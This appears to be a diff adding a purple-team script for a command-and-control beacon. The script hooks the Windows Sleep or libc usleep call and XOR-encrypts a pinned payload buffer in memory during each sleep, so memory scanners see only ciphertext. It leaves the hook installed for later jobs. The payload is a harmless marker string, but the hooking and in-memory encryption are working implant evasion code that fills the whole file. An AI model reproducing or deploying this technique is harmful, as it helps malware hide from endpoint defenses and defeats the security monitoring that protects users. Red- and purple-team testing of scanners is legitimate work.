@@ -1,0 +1,44 @@
+# Sleep-obfuscation job, LIVE on a beacon — installs a dispatch hook on the
+# agent's own Sleep call and leaves it in place: the payload buffer carried
+# by THIS job stays XOR-encrypted in memory for the whole duration of every
+# sleep, restored on wake. A second job (sleep_trigger) then exercises the
+# hook without knowing anything about it — that is the purple-team point:
+# API behavior was redefined from bytecode, and a memory scanner sweeping
+# the process during the sleeps sees only ciphertext.
+
+def proc_3600(ms):
+    b = mem.to_bytes(SECRET_H)
+    mem.write(SECRET_H, 0, bytes.xor(b, KEY))
+    print("hook: sleep(", ms, ") - payload encrypted in memory")
+    r = ffi.call(ffi.import_(H_LIB, "__orig." + H_SYM), ms)
+    mem.write(SECRET_H, 0, bytes.xor(mem.to_bytes(SECRET_H), KEY))
+    print("hook: wake - payload restored")
+    return r
+
+
+def main():
+    PAYLOAD = bytes.from_hex("7061796c6f61643a206c61756e636820707572706c652032303234")
+    KEY = bytes.from_hex("e8bab0cac5e2e82743ada3dae81ae05493e82c076a69ff141b2152")
+    if sys.os_name() == "windows":
+        H_LIB = "kernel32.dll"
+        H_SYM = "Sleep"
+        ms = 400
+    else:
+        H_LIB = "libc.so.6"
+        H_SYM = "usleep"
+        ms = 400000
+
+    SECRET_H = mem.pin_persist(PAYLOAD)
+    f = ffi.import_(H_LIB, H_SYM)
+    hid = hook.install(f, 3600)
+    print("hook on " + H_SYM + ", id =", hid)
+    print("beacon sleeps now...")
+
+    i = 0
+    while i < 3:
+        i = i + 1
+        ffi.call(f, ms)
+
+    print("scan view while awake:", bytes.to_hex(mem.to_bytes(SECRET_H)))
+    print("hook stays installed for the next job")
+    return 0
